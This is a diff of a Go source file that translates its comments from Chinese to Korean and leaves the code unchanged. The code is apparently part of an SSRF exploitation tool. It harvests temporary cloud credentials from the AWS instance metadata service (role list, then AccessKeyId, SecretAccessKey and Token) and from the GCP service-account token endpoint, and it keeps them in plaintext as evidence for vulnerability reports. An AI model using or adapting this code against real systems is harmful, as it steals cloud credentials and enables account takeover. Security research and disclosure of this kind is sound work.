@@ -10,16 +10,16 @@ import (
 	"time"
 )
 
-// CloudCredentials 是从云元数据服务提取的临时凭据（目标侧泄露物，明文保真——
-// 第一方 SRC 递交需原值，脱敏会被判证据不足）。
+// CloudCredentials는 클라우드 메타데이터 서비스에서 추출한 임시 자격 증명입니다(대상 측 유출물, 평문 그대로 보존——
+// 퍼스트파티 SRC 제출에는 원본 값이 필요하며, 마스킹하면 증거 불충분으로 판정된다).
 type CloudCredentials struct {
 	Provider       string            `json:"provider"` // aws | gcp
 	Role           string            `json:"role,omitempty"`
-	Fields         map[string]string `json:"fields"` // AccessKeyId/SecretAccessKey/Token 或 access_token 等
+	Fields         map[string]string `json:"fields"` // AccessKeyId/SecretAccessKey/Token 또는 access_token 등
 	ValidationHint string            `json:"validation_hint,omitempty"`
 }
 
-// probeGetHeaders 带自定义头的探针 GET（GCP 元数据要 Metadata-Flavor、IMDSv2 要
+// probeGetHeaders 사용자 지정 헤더가 있는 프로브 GET(GCP 메타데이터에는 Metadata-Flavor, IMDSv2에는
 // X-aws-ec2-metadata-token）。
 func probeGetHeaders(ctx context.Context, client *http.Client, probeURL string, hdr http.Header) (string, http.Header, time.Duration, error) {
 	ctx, cancel := context.WithTimeout(ctx, 20*time.Second)
@@ -39,8 +39,8 @@ func probeGetHeaders(ctx context.Context, client *http.Client, probeURL string, 
 	return string(body), resp.Header, time.Since(start), nil
 }
 
-// ProbeCloudMeta 是云元数据深取的入口：在 meta_aws / meta_gcp 探针命中后调用，
-// 尝试从元数据服务提取临时凭据。失败静默（凭据提取是加分证据不是门槛）。
+// ProbeCloudMeta는 클라우드 메타데이터 심층 조회의 진입점이다: meta_aws / meta_gcp 프로브가 적중한 뒤 호출된다,
+// 메타데이터 서비스에서 임시 자격 증명 추출을 시도합니다. 실패는 조용히 처리합니다(자격 증명 추출은 가점 증거일 뿐 필수 조건은 아닙니다).
 func ProbeCloudMeta(ctx context.Context, client *http.Client, metaURL, provider string) []CloudCredentials {
 	var out []CloudCredentials
 	switch provider {
@@ -52,15 +52,15 @@ func ProbeCloudMeta(ctx context.Context, client *http.Client, metaURL, provider 
 	return out
 }
 
-// fetchAWSCreds 尝试 AWS IMDS 凭据链：
-// GET /latest/api/token（IMDSv2 的 PUT 才合法，GET 探测区分 v1/v2）
-// → GET /latest/meta-data/iam/security-credentials/（角色列表）
-// → GET /latest/meta-data/iam/security-credentials/<role>（凭据 JSON）。
-// SSRF 载荷只能 GET，所以 v2-only 实例（PUT token 强制）会失败——note 说明。
+// fetchAWSCreds는 AWS IMDS 자격 증명 체인을 시도합니다:
+// GET /latest/api/token (IMDSv2는 PUT만 유효하며, GET 탐지로 v1/v2를 구분)
+// → GET /latest/meta-data/iam/security-credentials/ (역할 목록)
+// → GET /latest/meta-data/iam/security-credentials/<role> (자격 증명 JSON).
+// SSRF 페이로드는 GET만 가능하므로 v2-only 인스턴스(PUT token 강제)는 실패함——note에 설명.
 func fetchAWSCreds(ctx context.Context, client *http.Client, metaURL string) []CloudCredentials {
 	base := strings.TrimRight(strings.TrimPrefix(metaURL, "file://"), "/")
-	// metaURL 可能是 file:///169.254.169.254 形态吗？不是——meta_aws 探针是
-	// http://169.254.169.254/latest/meta-data/，直接派生路径。
+	// metaURL이 file:///169.254.169.254 형태일 수 있나? 아니다 — meta_aws 프로브는
+	// http://169.254.169.254/latest/meta-data/, 직접 파생된 경로.
 	_ = base
 	roleListURL := strings.TrimSuffix(metaURL, "/") + "/iam/security-credentials/"
 	body, _, _, err := probeGet(ctx, client, roleListURL)
@@ -87,12 +87,12 @@ func fetchAWSCreds(ctx context.Context, client *http.Client, metaURL string) []C
 	return nil
 }
 
-// fetchGCPToken 取 GCP 默认服务账号 token（必须带 Metadata-Flavor 头）。
+// fetchGCPToken은 GCP 기본 서비스 계정 token을 가져옵니다(Metadata-Flavor 헤더 필수).
 func fetchGCPToken(ctx context.Context, client *http.Client, metaURL string) []CloudCredentials {
-	// meta_gcp 探针 URL 指向 computeMetadata 根；token 路径固定派生。
+	// meta_gcp 프로브 URL은 computeMetadata 루트를 가리킵니다; token 경로는 고정적으로 파생됩니다.
 	tokenURL := "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
 	if strings.Contains(metaURL, "169.254") {
-		// 探针走了 IP 形态的场景：token 路径仍用域名（GCP 元数据域名解析固定）。
+		// 프로브가 IP 형태를 사용한 시나리오: token 경로는 여전히 도메인을 사용합니다(GCP 메타데이터 도메인 확인은 고정).
 		tokenURL = "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
 	}
 	hdr := http.Header{}
@@ -117,7 +117,7 @@ func fetchGCPToken(ctx context.Context, client *http.Client, metaURL string) []C
 	}}
 }
 
-// parseAWSCredJSON 解析 IMDS 凭据 JSON（AccessKeyId/SecretAccessKey/Token）。
+// parseAWSCredJSON은 IMDS 자격 증명 JSON(AccessKeyId/SecretAccessKey/Token)을 파싱합니다.
 func parseAWSCredJSON(body string) *CloudCredentials {
 	var cred struct {
 		Code            string `json:"Code"`
@@ -139,13 +139,13 @@ func parseAWSCredJSON(body string) *CloudCredentials {
 	return &CloudCredentials{Provider: "aws", Fields: fields}
 }
 
-// looksLikeRoleList 宽松判定角色列表响应（IMDS 返回逐行角色名）。
+// looksLikeRoleList는 역할 목록 응답을 느슨하게 판정합니다(IMDS가 역할 이름을 줄마다 반환).
 func looksLikeRoleList(body string) bool {
 	l := strings.TrimSpace(body)
 	return l != "" && !strings.HasPrefix(l, "{") && !strings.Contains(l, "<") && strings.Count(l, "\n") >= 0 && len(l) < 2048
 }
 
-// splitRoles 拆角色名（逐行）。
+// splitRoles는 역할 이름을 분리합니다(줄 단위).
 func splitRoles(body string) []string {
 	var out []string
 	for _, l := range strings.Split(strings.TrimSpace(body), "\n") {
@@ -156,7 +156,7 @@ func splitRoles(body string) []string {
 	return out
 }
 
-// regionHint 给 STS 验证指引一个默认区域占位（凭据区域未知时 us-east-1 可用）。
+// regionHint는 STS 검증 안내에 기본 리전 자리표시자를 제공합니다(자격 증명 리전을 모를 때 us-east-1 사용 가능).
 func regionHint() string { return "us-east-1" }
 
 var _ = fmt.Sprintf
